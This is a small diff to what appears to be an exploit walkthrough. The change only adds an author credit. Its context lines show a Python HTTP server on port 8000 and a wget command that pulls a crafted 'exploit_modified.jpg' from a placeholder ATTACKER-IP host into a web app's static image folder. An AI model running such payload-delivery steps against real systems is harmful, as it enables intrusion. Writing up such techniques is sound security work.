@@ -40,3 +40,11 @@ python3 -m http.server 8000
 cd /opt/.../static/img/
 wget http://ATTACKER-IP:8000/exploit_modified.jpg -O crafted.jpg
 ```
+
+---
+
+<div align="center">
+
+**Author / Gresa Hisa**
+
+</div>
